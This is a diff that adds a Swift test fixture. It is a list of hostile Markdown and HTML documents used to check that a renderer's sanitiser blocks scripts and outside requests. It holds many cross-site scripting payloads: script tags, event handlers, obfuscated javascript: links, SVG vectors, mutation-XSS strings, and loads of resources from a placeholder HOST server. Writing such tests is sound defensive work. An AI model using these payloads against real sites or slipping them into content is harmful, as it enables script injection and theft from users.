@@ -1,0 +1,113 @@
+/// Each is Markdown, and is also tried as HTML. HOST becomes the address of a server that must hear nothing. What would
+/// run sets `ran`; `evil` is in every name and local address.
+let hostileDocuments: [(String, String)] = [
+    // Scripts and handlers.
+    ("script", "<script>window.ran=1</script>\n\n<script src=\"HOST/evil.js\"></script>\n\n<script type=module>window.ran=1</script>"),
+    ("script in broken tags", "<scr<script>ipt>window.ran=1</scr</script>ipt>\n\n<IMG \"\"\"><SCRIPT>window.ran=1</SCRIPT>\">\n\n<script/x>window.ran=1</script\n>"),
+    ("onerror", "<img src=evil onerror=window.ran=1>\n\n<img src=evil onerror=window.ran=1//\n\n<img/src=evil/onerror=window.ran=1>"),
+    ("handlers of every kind", "<p onclick=ran=1 onpointerenter=ran=1 onfocus=ran=1 oncontentvisibilityautostatechange=ran=1>a</p><details open ontoggle=ran=1>b</details><video onloadstart=ran=1 src=evil></video><body onload=ran=1><svg onload=ran=1></svg><marquee onstart=ran=1>c</marquee><input type=checkbox onclick=ran=1>"),
+    ("handlers with odd separators", "<img\u{0C}src=evil\u{0C}onerror=ran=1><img src=\"evil\"onerror=ran=1><svg/onload=ran=1><p/onclick=ran=1 OnClIcK=ran=1>x</p>"),
+    ("an attribute that never ends", "<img src=evil title=\"\n\n<img src=evil onerror=ran=1>\n\n"),
+
+    // Addresses.
+    ("javascript links", "[a](javascript:window.ran=1) <javascript:window.ran=1> [b][c] ![d](javascript:window.ran=1)\n\n[c]: javascript:window.ran=1"),
+    ("javascript links in capitals", "[a](JaVaScRiPt:ran=1) <a href=JAVASCRIPT:ran=1>b</a>"),
+    ("javascript links with tabs and breaks", "<a href=\"java\tscript:ran=1\">a</a><a href=\"java\nscript:ran=1\">b</a><a href=\"\u{1} javascript:ran=1\">c</a><a href=\"javascript\r\n:ran=1\">d</a>"),
+    ("javascript links in entities", "[a](&#106;avascript:ran=1) [b](java&Tab;script&colon;ran=1) <a href=\"&#x6A&#x61vascript&colon;ran=1\">c</a> <a href=\"java&NewLine;script:ran=1\">d</a> <a href=\"&#1;javascript:ran=1\">e</a>"),
+    ("javascript links with escapes", "[a](javascript\\:ran=1) [b](java%73cript:ran=1) [c](<javascript:ran=1>) [d](javascript&#58;ran=1)"),
+    ("vbscript, file and data links", "[a](vbscript:ran) [b](file:///etc/evil) [c](data:text/html,<script>ran=1</script>) [d](DATA:text/html;base64,PHNjcmlwdD4=) <a href=\"dat\na:text/html,x\">e</a> [f](data:image/svg+xml,<svg/onload=ran=1>)"),
+    ("links into the app and other apps", "[a](mid-app://app/evil) [b](mid-file://evil) [c](blob:evil) [d](about:blank) [e](x-apple.systempreferences:evil) [f](view-source:evil) [g](feed:javascript:ran=1) [h](ftp://example.com/evil) [i](sms:evil)"),
+    ("data that is no picture", "<img src=\"data:text/html,<script>ran=1</script>\"> <video src=\"data:image/png,x\"></video> <img src=\" data:image/../text/html,x\"> <img src=\"data:text/html,evil\">"),
+    ("a picture that is a script", "![x](data:image/svg+xml,%3Csvg%20xmlns=%22http://www.w3.org/2000/svg%22%20onload=%22top.ran=1%22%3E%3Cscript%3Etop.ran=1%3C/script%3E%3Cimage%20href=%22HOST/evil.png%22/%3E%3C/svg%3E)"),
+    ("drawings as pictures, in every spelling", ["image/svg+xml", "IMAGE/SVG+XML;charset=utf-8", " image/svg+xml ;base64", "image/svg%2Bxml", "image/s\tvg+xml", "image/&#115;vg+xml", "%69mage/svg+xml", "image/svg+xml;image/png", "image/svg", "image/svg +xml"].map { "<img alt=a src=\"data:\($0),%3Csvg/%3E\">" }.joined()),
+    ("srcset and picture", "<img srcset=\"HOST/evil.png 1x, javascript:ran=1 2x\"><img srcset=\"HOST/evil.png\" src=\"evil.png\"><img srcset=\"a.png 1x,file:///evil 2x\"><picture><source srcset=\"HOST/evil.webp\"><img src=\"HOST/evil.png\"></picture>"),
+    ("a link that pings", "<a href=\"https://example.com\" ping=\"HOST/evil\" target=\"mid\" download=\"evil\" rel=\"prefetch\">a</a>"),
+
+    // Requests without a click.
+    ("pictures and media load nothing", "![a](HOST/evil.png) ![b](evil.png) ![c](//127.0.0.1/evil.png) <video autoplay src=HOST/evil.mp4 poster=HOST/evil.png></video> <audio autoplay src=evil.mp3></audio> <video><source src=HOST/evil.mov><track default src=HOST/evil.vtt></video>"),
+    ("old ways to load a picture", "<table background=\"HOST/evil.png\"><tr><td background=\"HOST/evil.png\">x</td></tr></table><body background=\"HOST/evil.png\"><img lowsrc=HOST/evil.png dynsrc=HOST/evil.png><input type=image src=HOST/evil.png><image src=HOST/evil.png>"),
+    ("link", "<link rel=stylesheet href=HOST/evil.css><link rel=preload as=image href=HOST/evil.png><link rel=dns-prefetch href=HOST><link rel=icon href=evil.png>"),
+    ("object, embed and applet", "<object data=\"HOST/evil.swf\"><param name=x value=y>inside</object><embed src=\"evil.html\"><applet code=evil></applet>"),
+    ("a style with an address", "<p style=\"background:url(HOST/evil.png)\">a</p><p style=\"b\\61 ckground:u\\72l(HOST/evil.png)\">b</p>"),
+    ("lazy pictures and hints", "<img loading=eager fetchpriority=high src=HOST/evil.png><img src=HOST/evil.png crossorigin referrerpolicy=unsafe-url>"),
+
+    // Pages in the page.
+    ("iframe", "<iframe src=\"evil.html\"></iframe>\n\n<iframe src=\"HOST/evil\" onload=ran=1 name=mid></iframe>"),
+    ("iframe with its own text", "<iframe srcdoc=\"<script>top.ran=1</script>\"></iframe><iframe src=\"javascript:top.ran=1\" title=\"<img src=evil onerror=ran=1>\"></iframe>"),
+    ("iframe around markup", "<iframe><img src=evil onerror=ran=1></iframe><iframe src=evil><script>ran=1</script>"),
+    ("frames", "<frameset><frame src=evil.html></frameset><portal src=evil></portal><fencedframe></fencedframe>"),
+
+    // The page itself.
+    ("form", "<form action=\"HOST/evil\" id=evil><input name=q autofocus value=1><button>Go</button><select name=s><option>o</select><textarea name=t>x</textarea></form>"),
+    ("a button for a form elsewhere", "<button form=evil formaction=javascript:ran=1>a</button><input type=submit form=evil><label for=own-field>b</label><input list=evil>"),
+    ("inputs that aren't tasks", "<input><input type=text value=x><input type=password><input type=file><input type=\"CHECKBOX \"><input type=radio name=evil checked>"),
+    ("meta", "<meta http-equiv=refresh content=\"0;url=HOST/evil\"><meta http-equiv=Content-Security-Policy content=\"default-src *\"><meta name=viewport content=\"width=100\">"),
+    ("base", "<base href=\"HOST/evil/\" target=_blank>\n\n[a](evil)"),
+    ("title, html and body", "<title>evil</title><html class=evil dir=rtl><head></head><body class=evil bgcolor=red text=red>x</body></html>"),
+    ("closing what isn't its own", "</div></div></div></body></html><p>after</p><!-- </div> -->"),
+    ("style element", "<style>#outside, .own { display: none } @import 'HOST/evil.css'</style>\n\n<style media=all>\n* { color: red }"),
+    ("style attribute", "<div style=\"position:fixed;inset:0;z-index:99999;background:red\">x</div><p STYLE='color:red'>y</p>"),
+    ("the app's own class names", "<div class=\"own cm-editor cm-content cm-tooltip\">x</div><div id=contents class=\"cm-editor\">y</div>"),
+    ("something on top of the page", "<dialog open>a</dialog><div popover=manual id=evil>b</div><button popovertarget=evil>c</button><marquee width=9999>d</marquee>"),
+    ("focus and typing", "<a href=x autofocus tabindex=1 accesskey=s>a</a><p contenteditable autofocus>b</p><p draggable=true inert hidden>c</p>"),
+    ("details in the app's group", "<details name=group open><summary>a</summary>b</details>"),
+    ("wide and negative sizes", "<img width=-1 height=99999999 hspace=-500 vspace=-500 src=evil><table width=99999999 cellspacing=-9><tr><td>x</td></tr></table>"),
+    ("parts, slots and templates", "<template><img src=evil onerror=ran=1></template><template shadowrootmode=open><script>ran=1</script></template><slot name=evil>s</slot><x-evil is=evil>t</x-evil><p part=evil exportparts=evil>u</p>"),
+
+    // Names.
+    ("ids of the page", "<p id=mid>a</p><p id=webkit>b</p><p id=contents>c</p><p id=outside>d</p><p id=location>e</p><p id=evil>f</p>"),
+    ("names of the page", "<a name=mid>a</a><img name=getElementById><img name=body id=cookie><form name=evil></form><embed name=webkit><object name=evil id=mid></object><a id=evil name=evil>1</a><a id=evil name=x>2</a>"),
+    ("headings named like the page", "# mid\n\n## contents\n\n# webkit\n\n# location\n\n# __proto__\n\n# constructor"),
+    ("a form that hides its own properties", "<form id=evil onclick=ran=1><input name=attributes><input name=parentNode><input name=nodeName><input name=removeChild><input name=childNodes></form>"),
+    ("a form in a form", "<form id=evil><form><input name=attributes></form></form><input form=evil name=nextSibling>"),
+    ("references by id", "<p aria-labelledby=own-field aria-owns=outside aria-controls=outside aria-activedescendant=outside aria-live=assertive role=alert>x</p><img usemap=#evil src=evil><map name=evil><area href=javascript:ran=1></map><table><tr><td headers=outside>y</table>"),
+    ("prefix written already", "<p id=user-content-mid>a</p><a href=#user-content-mid>b</a><a name=\"user-content- x\">c</a><p id=\"\">d</p><p id=\" \">e</p>"),
+
+    // Drawings.
+    ("svg script", "<svg><script>ran=1</script><script href=\"HOST/evil.js\"/><script xlink:href=\"data:text/javascript,ran=1\"/></svg>"),
+    ("svg foreignObject", "<svg><foreignObject><body onload=ran=1><iframe src=javascript:top.ran=1></iframe><img src=evil onerror=ran=1></body></foreignObject></svg>"),
+    ("svg handlers", "<svg onload=ran=1><g onclick=ran=1><path d=\"M0 0\" onfocus=ran=1 tabindex=1 /></g><animate onbegin=ran=1 attributeName=x dur=1s /></svg>"),
+    ("svg references", "<svg><image href=\"HOST/evil.png\"/><image xlink:href=\"evil.png\"/><use href=\"evil.svg#x\"/><use xlink:href=\"data:image/svg+xml,<svg id=x onload=ran=1>#x\"/><feImage href=\"HOST/evil.png\"/><a href=\"javascript:ran=1\"><text>x</text></a><a xlink:href=\"javascript:ran=1\"><text>y</text></a></svg>"),
+    ("svg animated link", "<svg><a href=\"#x\"><animate attributeName=href values=\"javascript:ran=1\"/><set attributeName=\"xlink:href\" to=\"javascript:ran=1\"/><text>x</text></a><animateTransform attributeName=transform /></svg>"),
+    ("svg paint from elsewhere", "<svg><rect width=9 height=9 fill=\"url(HOST/evil.svg#a)\" stroke=\"url('evil.svg#a')\" clip-path=\"url(HOST/evil.svg#c)\" marker-start=\"url( evil.svg#m )\" /><rect fill=\"URL(HOST/evil.svg#a)\" mask=\"url(HOST/evil.svg#a)\" filter=\"url(HOST/evil.svg#a)\" cursor=\"url(HOST/evil.cur), auto\"/></svg>"),
+    ("svg paint with escapes", "<svg><rect fill=\"u\\72l(HOST/evil.svg#a)\" stroke=\"\\75 rl(HOST/evil.svg#a)\" clip-path=\"url(\\48OST/evil.svg#c)\" marker-end='url(#a) url(HOST/evil.svg#a)' /><rect fill=\"image-set('HOST/evil.png' 1x)\" stroke=\"src('HOST/evil.png')\" color=\"var(--x, url(HOST/evil))\" /></svg>"),
+    ("svg style", "<svg><style>@import 'HOST/evil.css'; * { fill: red }</style><style><![CDATA[</style><img src=evil onerror=ran=1>]]></style><rect style=\"fill:url(HOST/evil.svg#a)\" class=\"own\"/></svg>"),
+    ("svg over the page", "<svg overflow=visible transform=\"translate(-500 -500) scale(99)\" style=\"position:fixed\" width=9 height=9><rect width=9999 height=9999 fill=red /></svg>"),
+    ("svg listeners and media", "<svg><handler type=\"text/javascript\" ev:event=\"load\">ran=1</handler><listener event=load handler=#evil /><video src=HOST/evil.mp4 /><audio src=HOST/evil.mp3 /><iframe src=evil /><discard/></svg>"),
+    ("svg that multiplies", "<svg><defs><g id=a><path d=\"M0 0h1\"/></g><g id=b><use href=#a /><use href=#a /></g><g id=c><use href=#b /><use href=#b /></g></defs><use href=#c /></svg>"),
+
+    // HTML that means something else the second time.
+    ("mutation: style in svg", "<svg></p><style><a id=\"</style><img src=evil onerror=ran=1>\"></style></svg>"),
+    ("mutation: title in svg", "<svg><title><a id=\"</title><img src=evil onerror=ran=1>\"></a></title></svg>"),
+    ("mutation: desc in svg", "<svg><desc><style><img title=\"</style><img src=evil onerror=ran=1>\"></desc><p>x</p></svg>"),
+    ("mutation: math and mglyph", "<form><math><mtext></form><form><mglyph><style></math><img src=evil onerror=ran=1>"),
+    ("mutation: math, table and comment", "<math><mtext><table><mglyph><style><!--</style><img title=\"--&gt;&lt;img src=evil onerror=ran=1&gt;\">"),
+    ("mutation: annotation-xml", "<math><annotation-xml encoding=\"text/html\"><style><img title=\"</style><img src=evil onerror=ran=1>\"></annotation-xml></math>"),
+    ("mutation: svg in math", "<math><mi><svg><mi><style><img title=\"</style><img src=evil onerror=ran=1>\"></style></mi></svg></mi></math>"),
+    ("mutation: noscript", "<noscript><p title=\"</noscript><img src=evil onerror=ran=1>\"></noscript>"),
+    ("mutation: raw text elements", "<xmp><p title=\"</xmp><img src=evil onerror=ran=1>\"></xmp><noembed><p title=\"</noembed><img src=evil onerror=ran=1>\"></noembed><noframes><p title=\"</noframes><img src=evil onerror=ran=1>\"></noframes>"),
+    ("mutation: textarea and title", "<textarea><p title=\"</textarea><img src=evil onerror=ran=1>\"></textarea><title><p title=\"</title><img src=evil onerror=ran=1>\"></title>"),
+    ("mutation: plaintext and listing", "<listing>\n\n<img src=evil onerror=ran=1></listing><pre>\n\n&lt;img src=evil onerror=ran=1></pre><plaintext><img src=evil onerror=ran=1>"),
+    ("mutation: comments", "<!--><img src=evil onerror=ran=1>-->\n\n<!--!> <img src=evil onerror=ran=1> --!>\n\n<!-- a -- > <img src=evil onerror=ran=1> -->\n\n<? <img src=evil onerror=ran=1> ?>\n\n<![CDATA[ <img src=evil onerror=ran=1> ]]>"),
+    ("mutation: text that looks like tags", "&lt;img src=evil onerror=ran=1&gt; `<img src=evil onerror=ran=1>` \\<img src=evil onerror=ran=1>"),
+    ("mutation: quotes in attributes", "<p title='\"><img src=evil onerror=ran=1>'>a</p><p title=\"`><img src=evil onerror=ran=1>\">b</p><img alt=\"</style></script></title><img src=evil onerror=ran=1>\">"),
+    ("mutation: links in links", "<a href=x><a href=javascript:ran=1><table><a href=y><tr><td><a href=javascript:ran=1>z</table></a></a>"),
+    ("mutation: tables and forms", "<table><form><tr><td><img src=evil onerror=ran=1><style></table><form><img src=evil onerror=ran=1></style>"),
+    ("mutation: very deep", String(repeating: "<div>", count: 600) + "<svg><style><a title=\"</style><img src=evil onerror=ran=1>\">" + String(repeating: "</div>", count: 600)),
+    ("mutation: deep formatting", String(repeating: "<b><p>", count: 60) + "<table><svg><title><style><img title=\"</style></title><img src=evil onerror=ran=1>\">"),
+
+    // Markdown's own ways into an attribute or a tag.
+    ("link and picture titles", "[a](/evil \"\\\" onmouseover=\\\"ran=1\") ![\"onerror=ran=1 x=\"](evil '\"><img src=evil onerror=ran=1>') [b](<\" onclick=\"ran=1>)"),
+    ("code language", "```\"><img/src=evil/onerror=ran=1>\nx\n```\n\n~~~js\"onclick=\"ran=1\n</code></pre><img src=evil onerror=ran=1>\n~~~"),
+    ("coloured code", "```html\n<img src=evil onerror=ran=1></code></pre><script>ran=1</script>\n```"),
+    ("footnotes", "x[^\"><img/src=evil/onerror=ran=1>] y^[<img src=evil onerror=ran=1>]\n\n[^\"><img/src=evil/onerror=ran=1>]: <script>ran=1</script>"),
+    ("headings and [TOC]", "# <img src=evil onerror=ran=1> `<img src=evil onerror=ran=1>` \"onclick=ran=1\n\n[TOC]\n\n## &lt;script>ran=1&lt;/script>"),
+    ("abbreviations", "ABC <b>ABC</b>\n\n*[ABC]: \"><img src=evil onerror=ran=1>\n*[b]: x"),
+    ("front matter", "---\ntitle: </code></pre><img src=evil onerror=ran=1>\nb: \"'><script>ran=1</script>\n---\n"),
+    ("tables", "| a |\n|:-:|\n| <img src=evil onerror=ran=1> \" style=\"x |\n"),
+    ("alerts and tasks", "> [!NOTE]\n> <script>ran=1</script>\n\n- [x] <img src=evil onerror=ran=1>\n- [ ] [a](javascript:ran=1)"),
+    ("definition lists and marks", "<b onclick=ran=1>a</b>\n: ==<img src=evil onerror=ran=1>== ++<script>ran=1</script>++ ^<svg/onload=ran=1>^"),
+    ("math that is not one yet", "$<img src=evil onerror=ran=1>$ \\(<script>ran=1</script>\\)\n\n```math\n\\href{javascript:ran=1}{x}</code><img src=evil onerror=ran=1>\n```"),
+    ("bare links", "https://example.com/\"onclick=\"ran=1 www.example.com/<img/src=evil/onerror=ran=1> evil@example.com\"onclick=ran=1"),
+    ("null characters", "<scr\u{0}ipt>ran=1</scr\u{0}ipt><img src=evil on\u{0}error=ran=1><a href=\"java\u{0}script:ran=1\">a</a>"),
+]
